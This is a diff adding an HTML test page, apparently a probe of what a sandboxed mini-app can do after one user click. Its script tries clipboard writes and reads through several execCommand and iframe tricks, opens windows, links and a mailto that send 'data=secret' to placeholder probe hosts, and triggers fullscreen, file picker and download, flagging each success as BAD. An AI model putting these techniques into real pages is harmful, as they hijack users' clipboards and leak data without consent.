@@ -1,0 +1,44 @@
+<style>
+body{margin:0;min-height:95vh;font:12px monospace;background:#fff;color:#111}textarea,iframe,object{position:absolute;left:-999px}.BAD{background:#c00;color:#fff}
+</style>
+<h3 id="sum">Click anywhere: every attempt below then runs with a real click</h3>
+<input type="file" id="file" style="position:absolute;left:-999px">
+<div id="out"></div>
+<script>
+// Browsers allow more right after a click: clipboard, windows, pickers.
+let n = 0;
+function say(name, bad, note) { const d = document.createElement("div"); d.className = bad ? "BAD" : "ok"; d.textContent = `${bad ? "BAD" : "ok"} ${name}: ${note}`; out.append(d); }
+const attempts = [
+  ["execCommand copy", () => { const t = document.createElement("textarea"); t.value = "via-exec"; document.body.append(t); t.select(); const r = document.execCommand("copy"); t.remove(); return r; }],
+  ["execCommand cut", () => { const t = document.createElement("textarea"); t.value = "mini-app-was-here-1"; document.body.append(t); t.select(); const r = document.execCommand("cut"); t.remove(); return r; }],
+  ["execCommand paste", () => { const t = document.createElement("textarea"); document.body.append(t); t.focus(); document.execCommand("paste"); const r = t.value; t.remove(); return r; }],
+  ["fresh frame copy", () => { const f = document.createElement("iframe"); document.body.append(f); const d = f.contentDocument; d.body.innerHTML = "<textarea>mini-app-was-here-2</textarea>"; d.querySelector("textarea").select(); const r = d.execCommand("copy"); f.remove(); return r; }],
+  ["frame by window[0] copy", () => { const d = document.createElement("div"); d.innerHTML = "<iframe></iframe>"; document.body.append(d); const w = window[window.length - 1]; w.document.body.innerHTML = "<textarea>mini-app-was-here-3</textarea>"; w.document.querySelector("textarea").select(); const r = w.document.execCommand("copy"); d.remove(); return r; }],
+  ["written frame copy", () => { const f = document.createElement("iframe"); document.body.append(f); const d = f.contentDocument; d.open(); d.write("<textarea>mini-app-was-here-4</textarea>"); d.close(); d.querySelector("textarea").select(); const r = d.execCommand("copy"); f.remove(); return r; }],
+  ["borrowed execCommand", () => { const f = document.createElement("iframe"); document.body.append(f); const e = f.contentWindow.Document.prototype.execCommand; const t = document.createElement("textarea"); t.value = "mini-app-was-here-5"; document.body.append(t); t.select(); const r = e.call(document, "copy"); f.remove(); t.remove(); return r; }],
+  ["detached doc copy", () => { const d = document.implementation.createHTMLDocument(""); return d.execCommand("copy"); }],
+  ["svg/object realm copy", () => { const o = document.createElement("object"); o.data = "about:blank"; document.body.append(o); const r = o.contentDocument.execCommand("copy"); o.remove(); return r; }],
+  ["clipboard.writeText", () => navigator.clipboard.writeText("mini-app-was-here-6").then(() => true)],
+  ["clipboard.write item", () => navigator.clipboard.write([new ClipboardItem({ "text/plain": new Blob(["mini-app-was-here-9"], { type: "text/plain" }) })]).then(() => true)],
+  ["frame navigator.clipboard", () => { const f = document.createElement("iframe"); document.body.append(f); return f.contentWindow.navigator.clipboard.writeText("mini-app-was-here-10").then(() => true); }],
+  ["clipboard.readText", () => navigator.clipboard.readText()],
+  ["window.open", () => !!open("https://leave-open.probe.example/?data=secret")],
+  ["fullscreen", () => document.documentElement.requestFullscreen().then(() => true)],
+  ["file picker", () => new Promise((r) => { file.onchange = () => r(true); file.click(); setTimeout(() => r(false), 700); })],
+  ["vibrate/share", () => navigator.share({ text: "x" }).then(() => true)],
+  ["link _blank", () => { const a = document.createElement("a"); a.href = "https://leave-link.probe.example/?data=secret"; a.target = "_blank"; document.body.append(a); a.click(); }],
+  ["link _top", () => { const a = document.createElement("a"); a.href = "https://leave-top.probe.example/?data=secret"; a.target = "_top"; document.body.append(a); a.click(); }],
+  ["link self", () => { const a = document.createElement("a"); a.href = "https://leave-self.probe.example/?data=secret"; document.body.append(a); a.click(); }],
+  ["download", () => { const a = document.createElement("a"); a.href = "data:text/plain,x"; a.download = "mini.txt"; document.body.append(a); a.click(); }],
+  ["select all, for the middle click", () => { setTimeout(() => getSelection().selectAllChildren(sum), 1600); }],
+  ["mailto", () => { location.href = "mailto:a@example.org?body=secret"; }],
+];
+addEventListener("click", async (event) => {
+  if (!event.isTrusted || n++) return;
+  // One per click event keeps the click's permission fresh for each.
+  await Promise.all(attempts.map(async ([name, act]) => {
+    try { const r = await act(); say(name, !!r, String(r).slice(0, 40)); } catch (e) { say(name, false, e.name); }
+  }));
+  setTimeout(() => { sum.textContent = "DONE, still here"; }, 1500);
+});
+</script>
